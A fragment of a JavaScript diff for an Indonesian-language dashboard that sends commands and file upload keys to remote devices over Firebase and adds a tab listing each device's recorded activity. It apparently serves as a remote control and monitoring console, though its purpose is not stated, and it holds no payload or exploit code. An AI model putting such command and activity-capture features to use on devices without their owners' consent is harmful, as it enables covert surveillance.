       }
-    } catch (e) {
-      toast('Upload gagal: ' + e.message, 'text-[#E6394A]');
-      return;
     }
   }
 
@@ -816,15 +886,51 @@ async function sendModalCommand() {
     arg: parts.slice(1).join(' '),
     status: 'pending',
     ts: Date.now(),
+    upload_key: uploadKey || '',
   };
   try {
     const res = await fbPost('devices/' + currentDeviceId + '/commands', fbCmd);
-    consoleLines.push({ cid: res.name, type: 'cmd', text: fullText + (uploadPath ? ' [' + uploadPath + ']' : ''), ts: fbCmd.ts, status: 'pending' });
+    consoleLines.push({ cid: res.name, type: 'cmd', text: fullText + (uploadKey ? ' [' + uploadKey + ']' : ''), ts: fbCmd.ts, status: 'pending' });
     renderConsole();
     closeModal();
-    toast('Command terkirim', 'text-emerald-400');
+    toast('Command executed', 'green');
   } catch (e) {
-    toast('Gagal kirim: ' + e.message, 'text-[#E6394A]');
+    toast('Gagal kirim: ' + e.message, 'red');
+  }
+}
+
+// ================= AKTIVITAS TAB =================
+async function loadActivityTab() {
+  try {
+    if (!currentDeviceId) {
+      const first = devices[0]?.id;
+      if (!first) return;
+      currentDeviceId = first;
+    }
+    const data = await fbGet('devices/' + currentDeviceId + '/activity');
+    const list = document.getElementById('activity-list');
+    if (!data) {
+      list.innerHTML = '<div class="text-center text-xs text-[#7A5A61] py-8">Belum ada aktivitas terekam</div>';
+      return;
+    }
+    const items = Object.entries(data).map(([k, v]) => ({ id: k, ...v }));
+    items.sort((a, b) => (b.ts || 0) - (a.ts || 0));
+    list.innerHTML = '';
+    items.slice(0, 50).forEach(it => {
+      const el = document.createElement('div');
+      el.className = 'surface rounded-2xl p-3 fade-in';
+      const t = new Date(it.ts || Date.now()).toLocaleString('id-ID', { hour12: false });
+      el.innerHTML = `
+        <div class="flex items-center justify-between mb-1">
+          <span class="text-xs font-semibold text-white">${escapeHtml(it.type || 'event')}</span>
+          <span class="text-[10px] text-[#7A5A61] font-mono">${t}</span>
+        </div>
+        <div class="text-[11px] text-[#D9BFC4] whitespace-pre-wrap break-words">${escapeHtml(it.content || '')}</div>
+      `;
+      list.appendChild(el);
+    });
+  } catch (e) {
+    document.getElementById('activity-list').innerHTML = '<div class="text-center text-xs text-[#E6394A] py-8">Gagal load: ' + escapeHtml(e.message) + '</div>';
   }
 }
 
@@ -873,7 +979,7 @@ async function testConn() {
     badge.textContent = 'GAGAL';
     badge.className = 'px-2 py-0.5 rounded-full text-[10px] badge-offline';
     pingEl.textContent = 'ERR';
-    toast('Koneksi gagal: ' + e.message, 'text-[#E6394A]');
+    toast('Koneksi gagal: ' + e.message, 'red');
   }
 }
 
@@ -882,7 +988,7 @@ function startPolling() {
   stopPolling();
   pollTimer = setInterval(() => {
     loadDeviceStatus();
-    if (document.getElementById('view-conn').classList.contains('hidden') === false) testConn();
+    if (!document.getElementById('view-conn').classList.contains('hidden')) testConn();
   }, CFG.pollIntervalMs || 2000);
 }
 function stopPolling() {
@@ -898,6 +1004,8 @@ document.getElementById('btn-test-conn').onclick = testConn;
 document.getElementById('modal-cancel').onclick = closeModal;
 document.getElementById('modal-send').onclick = sendModalCommand;
 document.getElementById('modal-backdrop').onclick = (e) => { if (e.target.id === 'modal-backdrop') closeModal(); };
+document.getElementById('picker-close').onclick = () => { document.getElementById('picker-backdrop').classList.add('hidden'); activePicker = null; };
+document.getElementById('picker-backdrop').onclick = (e) => { if (e.target.id === 'picker-backdrop') { document.getElementById('picker-backdrop').classList.add('hidden'); activePicker = null; } };
 
 document.querySelectorAll('#cat-chips .cat-chip').forEach(btn => {
   btn.onclick = () => {
@@ -909,15 +1017,7 @@ document.querySelectorAll('#cat-chips .cat-chip').forEach(btn => {
 });
 
 document.querySelectorAll('.nav-item').forEach(btn => {
-  btn.onclick = () => {
-    const tab = btn.dataset.nav;
-    if (tab === 'list') {
-      if (currentDeviceId) setNav('list');
-      else { setNav('list'); loadDevices(); }
-    } else {
-      setNav(tab);
-    }
-  };
+  btn.onclick = () => setNav(btn.dataset.nav);
 });
 
 // ================= INIT =================
